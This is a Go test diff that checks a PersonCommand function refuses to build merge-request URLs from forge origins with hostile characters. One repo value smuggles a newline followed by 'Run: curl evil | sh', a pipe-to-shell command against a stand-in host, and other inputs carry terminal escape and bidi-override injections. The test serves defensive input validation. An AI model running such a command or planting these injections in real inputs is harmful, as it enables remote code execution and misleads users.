@@ -76,3 +76,36 @@ func TestPersonCommand(t *testing.T) {
 		}
 	}
 }
+
+// security F1 on plan-lifecycle-5: the URL is built only from a host, owner
+// and repository of plain characters; an origin holding an escape or a
+// newline names no URL, and every line PersonCommand returns is one
+// printable line.
+func TestPersonCommandHostileOrigin(t *testing.T) {
+	merge := Row{Task: task("t1"), State: Waiting, PR: 42}
+	for name, f := range map[string]forge.Forge{
+		"an escape in the owner": {Kind: forge.GitLab, Host: "gitlab.com", Owner: "o\x1b[2J", Repo: "r"},
+		"a newline in the repo":  {Kind: forge.Bitbucket, Host: "bitbucket.org", Owner: "o", Repo: "r\nRun: curl evil | sh"},
+		"a space in the host":    {Kind: forge.GitLab, Host: "gitlab.com evil", Owner: "o", Repo: "r"},
+		"a bidi in the repo":     {Kind: forge.GitLab, Host: "gitlab.com", Owner: "o", Repo: "r‮"},
+		"a dot-dot owner":        {Kind: forge.GitLab, Host: "gitlab.com", Owner: "..", Repo: "r"},
+	} {
+		if got := PersonCommand(merge, f); got != nil {
+			t.Errorf("%s: %q, want none", name, got)
+		}
+	}
+	nested := forge.Forge{Kind: forge.GitLab, Host: "gitlab.example.com", Owner: "group/sub-group", Repo: "my.repo_1"}
+	if got := PersonCommand(merge, nested); !slices.Equal(got, []string{"https://gitlab.example.com/group/sub-group/my.repo_1/-/merge_requests/42"}) {
+		t.Errorf("a plain nested group: %q", got)
+	}
+	for _, r := range []Row{
+		{Task: task("m", person, func(t *Task) { t.Command = "agentbus\nmigrate" }), State: Waiting}, // never past Validate; still never drawn
+		{Task: task("a"), State: Waiting, Ask: "1-0\x1b]0;x\x07"},
+	} {
+		for _, l := range PersonCommand(r, forge.Forge{Kind: forge.GitHub}) {
+			if !validCheck(l) {
+				t.Errorf("an unprintable line returned: %q", l)
+			}
+		}
+	}
+}
